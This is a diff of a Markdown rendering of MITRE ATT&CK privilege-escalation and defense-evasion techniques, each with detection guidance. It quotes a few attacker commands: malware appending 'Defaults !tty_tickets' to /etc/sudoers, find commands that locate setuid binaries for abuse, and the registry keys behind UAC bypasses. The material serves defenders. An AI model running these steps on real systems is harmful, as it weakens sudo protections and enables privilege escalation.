@@ -22,7 +22,6 @@ Consider monitoring for <code>/usr/libexec/security_authtrampoline</code> execut
 On Linux, auditd can alert every time a user's actual ID and effective ID are different (this is what happens when you sudo). This technique is abusing normal functionality in macOS and Linux systems, but sudo has the ability to log all input and output based on the <code>LOG_INPUT</code> and <code>LOG_OUTPUT</code> directives in the <code>/etc/sudoers</code> file.
 
 There are many ways to perform UAC bypasses when a user is in the local administrator group on a system, so it may be difficult to target detection on all variations. Efforts should likely be placed on mitigation and collecting enough information on process launches and actions that could be performed before and after a UAC bypass is performed. Some UAC bypass methods rely on modifying specific, user-accessible Registry settings. Analysts should monitor Registry settings for unauthorized changes.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -59,7 +58,6 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >> * <code>eventvwr.exe</code> can auto-elevate and execute a specified binary or script.(Citation: enigma0x3 Fileless UAC Bypass)(Citation: Fortinet Fareit)
 >> 
 >> Another bypass is possible through some lateral movement techniques if credentials for an account with administrator privileges are known, since UAC is a single system security mechanism, and the privilege or integrity of a process running on one system will be unknown on remote systems and default to high integrity.(Citation: SANS UAC Bypass)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -73,8 +71,7 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >> * The <code>sdclt.exe</code> bypass uses the <code>[HKEY_CURRENT_USER]\Software\Microsoft\Windows\CurrentVersion\App Paths\control.exe</code> and <code>[HKEY_CURRENT_USER]\Software\Classes\exefile\shell\runas\command\isolatedCommand</code> Registry keys.(Citation: enigma0x3 sdclt app paths)(Citation: enigma0x3 sdclt bypass)
 >> 
 >> Analysts should monitor these Registry settings for unauthorized changes.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -90,7 +87,6 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1548.004 - Abuse Elevation Control Mechanism: Elevated Execution with Prompt</summary>
@@ -104,14 +100,12 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >> Although this API is deprecated, it still fully functions in the latest releases of macOS. When calling this API, the user will be prompted to enter their credentials but no checks on the origin or integrity of the program are made. The program calling the API may also load world writable files which can be modified to perform malicious behavior with elevated privileges.
 >> 
 >> Adversaries may abuse <code>AuthorizationExecuteWithPrivileges</code> to obtain root privileges in order to install malicious software on victims and install persistence mechanisms.(Citation: Death by 1000 installers; it's all broken!)(Citation: Carbon Black Shlayer Feb 2019)(Citation: OSX Coldroot RAT) This technique may be combined with [Masquerading](https://attack.mitre.org/techniques/T1036) to trick the user into granting escalated privileges to malicious code.(Citation: Death by 1000 installers; it's all broken!)(Citation: Carbon Black Shlayer Feb 2019) This technique has also been shown to work by modifying legitimate programs present on the machine that make use of this API.(Citation: Death by 1000 installers; it's all broken!)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Consider monitoring for <code>/usr/libexec/security_authtrampoline</code> executions which may indicate that <code>AuthorizationExecuteWithPrivileges</code> is being executed. MacOS system logs may also indicate when <code>AuthorizationExecuteWithPrivileges</code> is being called. Monitoring OS API callbacks for the execution can also be a way to detect this behavior but requires specialized security tooling.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -125,7 +119,6 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1548.001 - Abuse Elevation Control Mechanism: Setuid and Setgid</summary>
@@ -141,14 +134,12 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >> Adversaries can use this mechanism on their own malware to make sure they're able to execute in elevated contexts in the future.(Citation: OSX Keydnap malware) This abuse is often part of a "shell escape" or other actions to bypass an execution environment with restricted permissions.
 >> 
 >> Alternatively, adversaries may choose to find and target vulnerable binaries with the setuid or setgid bits already enabled (i.e. [File and Directory Discovery](https://attack.mitre.org/techniques/T1083)). The setuid and setguid bits are indicated with an "s" instead of an "x" when viewing a file's attributes via <code>ls -l</code>. The <code>find</code> command can also be used to search for such files. For example, <code>find / -perm +4000 2>/dev/null</code> can be used to find files with setuid set and <code>find / -perm +2000 2>/dev/null</code> may be used for setgid. Binaries that have these bits set may then be abused by adversaries.(Citation: GTFOBins Suid)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor the file system for files that have the setuid or setgid bits set. Monitor for execution of utilities, like chmod, and their command-line arguments to look for setuid or setguid bits being set.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -163,7 +154,6 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1548.003 - Abuse Elevation Control Mechanism: Sudo and Sudo Caching</summary>
@@ -181,14 +171,12 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >> Adversaries can also abuse poor configurations of these mechanisms to escalate privileges without needing the user's password. For example, <code>/var/db/sudo</code>'s timestamp can be monitored to see if it falls within the <code>timestamp_timeout</code> range. If it does, then malware can execute sudo commands without needing to supply the user's password. Additional, if <code>tty_tickets</code> is disabled, adversaries can do this from any tty for that user.
 >> 
 >> In the wild, malware has disabled <code>tty_tickets</code> to potentially make scripting easier by issuing <code>echo \'Defaults !tty_tickets\' >> /etc/sudoers</code>.(Citation: cybereason osx proton) In order for this change to be reflected, the malware also issued <code>killall Terminal</code>. As of macOS Sierra, the sudoers file has <code>tty_tickets</code> enabled by default.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> On Linux, auditd can alert every time a user's actual ID and effective ID are different (this is what happens when you sudo). This technique is abusing normal functionality in macOS and Linux systems, but sudo has the ability to log all input and output based on the <code>LOG_INPUT</code> and <code>LOG_OUTPUT</code> directives in the <code>/etc/sudoers</code> file.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -204,7 +192,6 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1548.006 - Abuse Elevation Control Mechanism: TCC Manipulation</summary>
@@ -219,14 +206,12 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >> 
 >> Adversaries may access restricted data or services protected by TCC through abusing applications previously granted permissions through [Process Injection](https://attack.mitre.org/techniques/T1055) or executing a malicious binary using another application. For example, adversaries can use Finder, a macOS native app with FDA permissions, to execute a malicious [AppleScript](https://attack.mitre.org/techniques/T1059/002). When executing under the Finder App, the malicious [AppleScript](https://attack.mitre.org/techniques/T1059/002) inherits access to all files on the system without requiring a user prompt. When System Integrity Protection (SIP) is disabled, TCC protections are also disabled. For a system without SIP enabled, adversaries can manipulate the TCC database to add permissions to their malicious executable through loading an adversary controlled TCC database using environment variables and [Launchctl](https://attack.mitre.org/techniques/T1569/001).(Citation: TCC macOS bypass)(Citation: TCC Database)
 >> 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -241,7 +226,6 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1548.005 - Abuse Elevation Control Mechanism: Temporary Elevated Cloud Access</summary>
@@ -261,14 +245,12 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >> While users require specific role assignments in order to use any of these features, cloud administrators may misconfigure permissions. This could result in escalation paths that allow adversaries to gain access to resources beyond what was originally intended.(Citation: Rhino Google Cloud Privilege Escalation)(Citation: Rhino Security Labs AWS Privilege Escalation)
 >> 
 >> **Note:** this technique is distinct from [Additional Cloud Roles](https://attack.mitre.org/techniques/T1098/003), which involves assigning permanent roles to accounts rather than abusing existing permissions structures to gain temporarily elevated access to resources. However, adversaries that compromise a sufficiently privileged account may grant another account they control [Additional Cloud Roles](https://attack.mitre.org/techniques/T1098/003) that would allow them to also abuse these features. This may also allow for greater stealth than would be had by directly using the highly privileged account, especially when logs do not clarify when role impersonation is taking place.(Citation: CrowdStrike StellarParticle January 2022)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -281,7 +263,6 @@ There are many ways to perform UAC bypasses when a user is in the local administ
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -311,7 +292,6 @@ There are many Windows API calls a payload can take advantage of to manipulate a
 Query systems for process and thread token information and look for inconsistencies such as user owns processes impersonating the local SYSTEM account.(Citation: BlackHat Atkinson Winchester Token Manipulation)
 
 Look for inconsistencies between the various fields that store PPID information, such as the EventHeader ProcessId from data collected via Event Tracing for Windows (ETW), Creator Process ID/Name from Windows event logs, and the ProcessID and ParentProcessID (which are also produced from ETW and other utilities such as Task Manager and Process Explorer). The ETW provided EventHeader ProcessId identifies the actual parent process.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -342,7 +322,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >> Creating processes with a token not associated with the current user may require the credentials of the target user, specific privileges to impersonate that user, or access to the token to be used. For example, the token could be duplicated via [Token Impersonation/Theft](https://attack.mitre.org/techniques/T1134/001) or created via [Make and Impersonate Token](https://attack.mitre.org/techniques/T1134/003) before being used to create a process.
 >> 
 >> While this technique is distinct from [Token Impersonation/Theft](https://attack.mitre.org/techniques/T1134/001), the techniques can be used in conjunction where a token is duplicated and then used to create a new process.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -352,8 +331,7 @@ Look for inconsistencies between the various fields that store PPID information,
 >> If an adversary is using a payload that calls the Windows token APIs directly, analysts may detect token manipulation only through careful analysis of user activity, examination of running processes, and correlation with other endpoint and network behavior.
 >> 
 >> Analysts can also monitor for use of Windows APIs such as <code>CreateProcessWithTokenW</code> and correlate activity with other suspicious behavior to reduce false positives that may be due to normal benign use by users and administrators.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -367,7 +345,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1134.003 - Access Token Manipulation: Make and Impersonate Token</summary>
@@ -379,7 +356,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >> Adversaries may make new tokens and impersonate users to escalate privileges and bypass access controls. For example, if an adversary has a username and password but the user is not logged onto the system the adversary can then create a logon session for the user using the `LogonUser` function.(Citation: LogonUserW function) The function will return a copy of the new session's access token and the adversary can use `SetThreadToken` to assign the token to a thread.
 >> 
 >> This behavior is distinct from [Token Impersonation/Theft](https://attack.mitre.org/techniques/T1134/001) in that this refers to creating a new user token instead of stealing or duplicating an existing one.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -389,8 +365,7 @@ Look for inconsistencies between the various fields that store PPID information,
 >> If an adversary is using a payload that calls the Windows token APIs directly, analysts can detect token manipulation only through careful analysis of user network activity, examination of running processes, and correlation with other endpoint and network behavior.
 >> 
 >> Analysts can also monitor for use of Windows APIs such as <code>LogonUser</code> and <code> SetThreadToken</code> and correlate activity with other suspicious behavior to reduce false positives that may be due to normal benign use by users and administrators.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -404,7 +379,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1134.004 - Access Token Manipulation: Parent PID Spoofing</summary>
@@ -418,7 +392,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >> Adversaries may abuse these mechanisms to evade defenses, such as those blocking processes spawning directly from Office documents, and analysis targeting unusual/potentially malicious parent-child process relationships, such as spoofing the PPID of [PowerShell](https://attack.mitre.org/techniques/T1059/001)/[Rundll32](https://attack.mitre.org/techniques/T1218/011) to be <code>explorer.exe</code> rather than an Office document delivered as part of [Spearphishing Attachment](https://attack.mitre.org/techniques/T1566/001).(Citation: CounterCept PPID Spoofing Dec 2018) This spoofing could be executed via [Visual Basic](https://attack.mitre.org/techniques/T1059/005) within a malicious Office document or any code that can perform [Native API](https://attack.mitre.org/techniques/T1106).(Citation: CTD PPID Spoofing Macro Mar 2019)(Citation: CounterCept PPID Spoofing Dec 2018)
 >> 
 >> Explicitly assigning the PPID may also enable elevated privileges given appropriate access rights to the parent process. For example, an adversary in a privileged user context (i.e. administrator) may spawn a new process and assign the parent as a process running as SYSTEM (such as <code>lsass.exe</code>), causing the new process to be elevated via the inherited access token.(Citation: XPNSec PPID Nov 2017)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -426,8 +399,7 @@ Look for inconsistencies between the various fields that store PPID information,
 >> Look for inconsistencies between the various fields that store PPID information, such as the EventHeader ProcessId from data collected via Event Tracing for Windows (ETW), Creator Process ID/Name from Windows event logs, and the ProcessID and ParentProcessID (which are also produced from ETW and other utilities such as Task Manager and Process Explorer). The ETW provided EventHeader ProcessId identifies the actual parent process.(Citation: CounterCept PPID Spoofing Dec 2018)
 >> 
 >> Monitor and analyze API calls to <code>CreateProcess</code>/<code>CreateProcessA</code>, specifically those from user/potentially malicious processes and with parameters explicitly assigning PPIDs (ex: the Process Creation Flags of 0x8XXX, indicating that the process is being created with extended startup information(Citation: Microsoft Process Creation Flags May 2018)). Malicious use of <code>CreateProcess</code>/<code>CreateProcessA</code> may also be proceeded by a call to <code>UpdateProcThreadAttribute</code>, which may be necessary to update process creation attributes.(Citation: Secuirtyinbits Ataware3 May 2019) This may generate false positives from normal UAC elevation behavior, so compare to a system baseline/understanding of normal system activity if possible.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -442,7 +414,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1134.005 - Access Token Manipulation: SID-History Injection</summary>
@@ -454,7 +425,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >> Adversaries may use SID-History Injection to escalate privileges and bypass access controls. The Windows security identifier (SID) is a unique value that identifies a user or group account. SIDs are used by Windows security in both security descriptors and access tokens. (Citation: Microsoft SID) An account can hold additional SIDs in the SID-History Active Directory attribute (Citation: Microsoft SID-History Attribute), allowing inter-operable account migration between domains (e.g., all values in SID-History are included in access tokens).
 >> 
 >> With Domain Administrator (or equivalent) rights, harvested or well-known SID values (Citation: Microsoft Well Known SIDs Jun 2017) may be inserted into SID-History to enable impersonation of arbitrary users/groups such as Enterprise Administrators. This manipulation may result in elevated access to local resources and/or access to otherwise inaccessible domains via lateral movement techniques such as [Remote Services](https://attack.mitre.org/techniques/T1021), [SMB/Windows Admin Shares](https://attack.mitre.org/techniques/T1021/002), or [Windows Remote Management](https://attack.mitre.org/techniques/T1021/006).
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -462,8 +432,7 @@ Look for inconsistencies between the various fields that store PPID information,
 >> Examine data in user’s SID-History attributes using the PowerShell <code>Get-ADUser</code> cmdlet (Citation: Microsoft Get-ADUser), especially users who have SID-History values from the same domain. (Citation: AdSecurity SID History Sept 2015) Also monitor account management events on Domain Controllers for successful and failed changes to SID-History. (Citation: AdSecurity SID History Sept 2015) (Citation: Microsoft DsAddSidHistory)
 >> 
 >> Monitor for Windows API calls to the <code>DsAddSidHistory</code> function. (Citation: Microsoft DsAddSidHistory)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -478,7 +447,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1134.001 - Access Token Manipulation: Token Impersonation/Theft</summary>
@@ -492,7 +460,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >> An adversary may perform [Token Impersonation/Theft](https://attack.mitre.org/techniques/T1134/001) when they have a specific, existing process they want to assign the duplicated token to. For example, this may be useful for when the target user has a non-network logon session on the system.
 >> 
 >> When an adversary would instead use a duplicated token to create a new process rather than attaching to an existing process, they can additionally [Create Process with Token](https://attack.mitre.org/techniques/T1134/002) using `CreateProcessWithTokenW` or `CreateProcessAsUserW`. [Token Impersonation/Theft](https://attack.mitre.org/techniques/T1134/001) is also distinct from [Make and Impersonate Token](https://attack.mitre.org/techniques/T1134/003) in that it refers to duplicating an existing token, rather than creating a new one.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -500,8 +467,7 @@ Look for inconsistencies between the various fields that store PPID information,
 >> If an adversary is using a standard command-line shell, analysts can detect token manipulation by auditing command-line activity. Specifically, analysts should look for use of the <code>runas</code> command. Detailed command-line logging is not enabled by default in Windows.(Citation: Microsoft Command-line Logging)
 >> 
 >> Analysts can also monitor for use of Windows APIs such as <code>DuplicateToken(Ex)</code>, <code> ImpersonateLoggedOnUser </code>, and <code> SetThreadToken </code> and correlate activity with other suspicious behavior to reduce false positives that may be due to normal benign use by users and administrators.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -515,7 +481,6 @@ Look for inconsistencies between the various fields that store PPID information,
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -543,7 +508,6 @@ BITS runs as a service and its status can be checked with the Sc query utility (
 Monitor usage of the [BITSAdmin](https://attack.mitre.org/software/S0190) tool (especially the ‘Transfer’, 'Create', 'AddFile', 'SetNotifyFlags', 'SetNotifyCmdLine', 'SetMinRetryDelay', 'SetCustomHeaders', and 'Resume' command options)(Citation: Microsoft BITS) Admin logs, PowerShell logs, and the Windows Event log for BITS activity.(Citation: Elastic - Hunting for Persistence Part 1) Also consider investigating more detailed information about jobs by parsing the BITS job database.(Citation: CTU BITS Malware June 2016)
 
 Monitor and analyze network activity generated by BITS. BITS jobs use HTTP(S) and SMB for remote connections and are tethered to the creating user and will only function when that user is logged on (this rule applies even if a user attaches the job to a service account).(Citation: Microsoft BITS)
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -578,7 +542,6 @@ An adversary may take advantage of that <code>build</code> API to build a custom
 <details><summary>Detection</summary>
 
 Monitor for unexpected Docker image build requests to the Docker daemon on hosts in the environment. Additionally monitor for subsequent network communication with anomalous IPs that have never been seen before in the environment that indicate the download of malicious code.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -621,7 +584,6 @@ Adversaries may use the information learned from these debugger checks during au
 Debugger related system checks will likely occur in the first steps of an operation but may also occur throughout as an adversary learns the environment. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as lateral movement, based on the information obtained. Detecting actions related to debugger identification may be difficult depending on the adversary's implementation and monitoring required. Monitoring for suspicious [Native API](https://attack.mitre.org/techniques/T1106) function calls as well as processes being spawned that gather a variety of system information or perform other forms of Discovery, especially in a short period of time, may aid in detection.
 
 Monitor debugger logs for signs of abnormal and potentially malicious activity.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -660,7 +622,6 @@ Sometimes a user's action may be required to open it for deobfuscation or decryp
 Detecting the action of deobfuscating or decoding files or information may be difficult depending on the implementation. If the functionality is contained within malware and uses the Windows API, then attempting to detect malicious behavior before or after the action may yield better results than attempting to perform analysis on loaded libraries or API calls. If scripts are used, then collecting the scripts for analysis may be necessary. Perform process and command-line monitoring to detect potentially malicious behavior related to scripts and system utilities such as [certutil](https://attack.mitre.org/software/S0160).
 
 Monitor the execution file paths and command-line arguments for common archive file applications and extensions, such as those for Zip and RAR archive tools, and correlate with other suspicious behavior to reduce false positives from normal user and administrator behavior.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -694,7 +655,6 @@ Containers can be deployed by various means, such as via Docker's <code>create</
 <details><summary>Detection</summary>
 
 Monitor for suspicious or unknown container images and pods in your environment. Deploy logging agents on Kubernetes nodes and retrieve logs from sidecar proxies for application pods to detect malicious activity at the cluster level. In Docker, the daemon log provides insight into remote API calls, including those that deploy containers. Logs for management services or applications used to deploy containers other than the native technologies themselves should also be monitored.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -732,7 +692,6 @@ Utilities, such as `NinjaCopy`, exist to perform these actions in PowerShell.(Ci
 Monitor handle opens on drive volumes that are made by processes to determine when they may directly access logical drives. (Citation: Github PowerSploit Ninjacopy)
 
 Monitor processes and command-line arguments for actions that could be taken to copy files from the logical drive and evade common file system protections. Since this technique may also be used through [PowerShell](https://attack.mitre.org/techniques/T1059/001), additional logging of PowerShell scripts is recommended.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -777,7 +736,6 @@ Adversaries may temporarily modify domain or tenant policy, carry out a maliciou
 It may be possible to detect domain policy modifications using Windows event logs. Group policy modifications, for example, may be logged under a variety of Windows event IDs for modifying, creating, undeleting, moving, and deleting directory service objects (Event ID 5136, 5137, 5138, 5139, 5141 respectively). Monitor for modifications to domain trust settings, such as when a user or application modifies the federation settings on the domain or updates domain authentication from Managed to Federated via ActionTypes <code>Set federation settings on domain</code> and <code>Set domain authentication</code>.(Citation: Microsoft - Azure Sentinel ADFSDomainTrustMods)(Citation: Microsoft 365 Defender Solorigate) This may also include monitoring for Event ID 307 which can be correlated to relevant Event ID 510 with the same Instance ID for change details.(Citation: Sygnia Golden SAML)(Citation: CISA SolarWinds Cloud Detection)
 
 Consider monitoring for commands/cmdlets and command-line arguments that may be leveraged to modify domain policy settings.(Citation: Microsoft - Update or Repair Federated domain) Some domain policy modifications, such as changes to federation settings, are likely to be rare.(Citation: Microsoft 365 Defender Solorigate)
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -809,7 +767,6 @@ Consider monitoring for commands/cmdlets and command-line arguments that may be 
 >> Malicious GPO modifications can be used to implement many other malicious behaviors such as [Scheduled Task/Job](https://attack.mitre.org/techniques/T1053), [Disable or Modify Tools](https://attack.mitre.org/techniques/T1562/001), [Ingress Tool Transfer](https://attack.mitre.org/techniques/T1105), [Create Account](https://attack.mitre.org/techniques/T1136), [Service Execution](https://attack.mitre.org/techniques/T1569/002),  and more.(Citation: ADSecurity GPO Persistence 2016)(Citation: Wald0 Guide to GPOs)(Citation: Harmj0y Abusing GPO Permissions)(Citation: Mandiant M Trends 2016)(Citation: Microsoft Hacking Team Breach) Since GPOs can control so many user and machine settings in the AD environment, there are a great number of potential attacks that can stem from this GPO abuse.(Citation: Wald0 Guide to GPOs)
 >> 
 >> For example, publicly available scripts such as <code>New-GPOImmediateTask</code> can be leveraged to automate the creation of a malicious [Scheduled Task/Job](https://attack.mitre.org/techniques/T1053) by modifying GPO settings, in this case modifying <code>&lt;GPO_PATH&gt;\Machine\Preferences\ScheduledTasks\ScheduledTasks.xml</code>.(Citation: Wald0 Guide to GPOs)(Citation: Harmj0y Abusing GPO Permissions) In some cases an adversary might modify specific user rights like SeEnableDelegationPrivilege, set in <code>&lt;GPO_PATH&gt;\MACHINE\Microsoft\Windows NT\SecEdit\GptTmpl.inf</code>, to achieve a subtle AD backdoor with complete control of the domain because the user account under the adversary's control would then be able to modify GPOs.(Citation: Harmj0y SeEnableDelegationPrivilege Right)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -824,8 +781,7 @@ Consider monitoring for commands/cmdlets and command-line arguments that may be 
 >> 
 >> 
 >> GPO abuse will often be accompanied by some other behavior such as [Scheduled Task/Job](https://attack.mitre.org/techniques/T1053), which will have events associated with it to detect. Subsequent permission value modifications, like those to SeEnableDelegationPrivilege, can also be searched for in events associated with privileges assigned to new logons (Event ID 4672) and assignment of user rights (Event ID 4704).
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -841,7 +797,6 @@ Consider monitoring for commands/cmdlets and command-line arguments that may be 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1484.002 - Domain or Tenant Policy Modification: Trust Modification</summary>
@@ -855,7 +810,6 @@ Consider monitoring for commands/cmdlets and command-line arguments that may be 
 >> Manipulating these trusts may allow an adversary to escalate privileges and/or evade defenses by modifying settings to add objects which they control. For example, in Microsoft Active Directory (AD) environments, this may be used to forge [SAML Tokens](https://attack.mitre.org/techniques/T1606/002) without the need to compromise the signing certificate to forge new credentials. Instead, an adversary can manipulate domain trusts to add their own signing certificate. An adversary may also convert an AD domain to a federated domain using Active Directory Federation Services (AD FS), which may enable malicious trust modifications such as altering the claim issuance rules to log in any valid set of credentials as a specified user.(Citation: AADInternals zure AD Federated Domain) 
 >> 
 >> An adversary may also add a new federated identity provider to an identity tenant such as Okta or AWS IAM Identity Center, which may enable the adversary to authenticate as any user of the tenant.(Citation: Okta Cross-Tenant Impersonation 2023) This may enable the threat actor to gain broad access into a variety of cloud-based services that leverage the identity tenant. For example, in AWS environments, an adversary that creates a new identity provider for an AWS Organization will be able to federate into all of the AWS Organization member accounts without creating identities for each of the member accounts.(Citation: AWS RE:Inforce Threat Detection 2024)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -863,8 +817,7 @@ Consider monitoring for commands/cmdlets and command-line arguments that may be 
 >> Monitor for modifications to domain trust settings, such as when a user or application modifies the federation settings on the domain or updates domain authentication from Managed to Federated via ActionTypes <code>Set federation settings on domain</code> and <code>Set domain authentication</code>.(Citation: Microsoft - Azure Sentinel ADFSDomainTrustMods) This may also include monitoring for Event ID 307 which can be correlated to relevant Event ID 510 with the same Instance ID for change details.(Citation: Sygnia Golden SAML)(Citation: CISA SolarWinds Cloud Detection)
 >> 
 >> Monitor for PowerShell commands such as: <code>Update-MSOLFederatedDomain –DomainName: "Federated Domain Name"</code>, or <code>Update-MSOLFederatedDomain –DomainName: "Federated Domain Name" –supportmultipledomain</code>.(Citation: Microsoft - Update or Repair Federated domain)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -880,7 +833,6 @@ Consider monitoring for commands/cmdlets and command-line arguments that may be 
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -902,7 +854,6 @@ Adversaries may abuse absent or weakly configured SPF, SKIM, and/or DMARC polici
 <details><summary>Detection</summary>
 
 None
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -936,7 +887,6 @@ Adversaries may identify and block certain user-agents to evade defenses and nar
 <details><summary>Detection</summary>
 
 Detecting the use of guardrails may be difficult depending on the implementation. Monitoring for suspicious processes being spawned that gather a variety of system information or perform other forms of [Discovery](https://attack.mitre.org/tactics/TA0007), especially in a short period of time, may aid in detection.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -965,14 +915,12 @@ Detecting the use of guardrails may be difficult depending on the implementation
 >> Similar to [Obfuscated Files or Information](https://attack.mitre.org/techniques/T1027), adversaries may use environmental keying to help protect their TTPs and evade detection. Environmental keying may be used to deliver an encrypted payload to the target that will use target-specific values to decrypt the payload before execution.(Citation: Kaspersky Gauss Whitepaper)(Citation: EK Impeding Malware Analysis)(Citation: Environmental Keyed HTA)(Citation: Ebowla: Genetic Malware)(Citation: Demiguise Guardrail Router Logo) By utilizing target-specific values to decrypt the payload the adversary can avoid packaging the decryption key with the payload or sending it over a potentially monitored network connection. Depending on the technique for gathering target-specific values, reverse engineering of the encrypted payload can be exceptionally difficult.(Citation: Kaspersky Gauss Whitepaper) This can be used to prevent exposure of capabilities in environments that are not intended to be compromised or operated within.
 >> 
 >> Like other [Execution Guardrails](https://attack.mitre.org/techniques/T1480), environmental keying can be used to prevent exposure of capabilities in environments that are not intended to be compromised or operated within. This activity is distinct from typical [Virtualization/Sandbox Evasion](https://attack.mitre.org/techniques/T1497). While use of [Virtualization/Sandbox Evasion](https://attack.mitre.org/techniques/T1497) may involve checking for known sandbox values and continuing with execution only if there is no match, the use of environmental keying will involve checking for an expected target-specific value that must match for decryption and subsequent execution to be successful.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Detecting the use of environmental keying may be difficult depending on the implementation. Monitoring for suspicious processes being spawned that gather a variety of system information or perform other forms of [Discovery](https://attack.mitre.org/tactics/TA0007), especially in a short period of time, may aid in detection.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -986,7 +934,6 @@ Detecting the use of guardrails may be difficult depending on the implementation
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1480.002 - Execution Guardrails: Mutual Exclusion</summary>
@@ -1002,14 +949,12 @@ Detecting the use of guardrails may be difficult depending on the implementation
 >> In Linux environments, malware may instead attempt to acquire a lock on a mutex file. If the malware is able to acquire the lock, it continues to execute; if it fails, it exits to avoid creating a second instance of itself.(Citation: Intezer RedXOR 2021)(Citation: Deep Instinct BPFDoor 2023)
 >> 
 >> Mutex names may be hard-coded or dynamically generated using a predictable algorithm.(Citation: ICS Mutexes 2015)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1023,7 +968,6 @@ Detecting the use of guardrails may be difficult depending on the implementation
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -1045,7 +989,6 @@ There have also been examples of vulnerabilities in public cloud infrastructure 
 <details><summary>Detection</summary>
 
 Exploitation for defense evasion may happen shortly after the system has been compromised to prevent detection during later actions for for additional tools that may be brought in and used. Detecting software exploitation may be difficult depending on the tools available. Software exploits may not always succeed or may cause the exploited process to become unstable or crash. Also look for behavior on the system that might indicate successful compromise, such as abnormal behavior of processes. This could include suspicious files written to disk, evidence of [Process Injection](https://attack.mitre.org/techniques/T1055) for attempts to hide execution or evidence of Discovery.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -1082,7 +1025,6 @@ Adversaries may also change permissions of symbolic links. For example, malware 
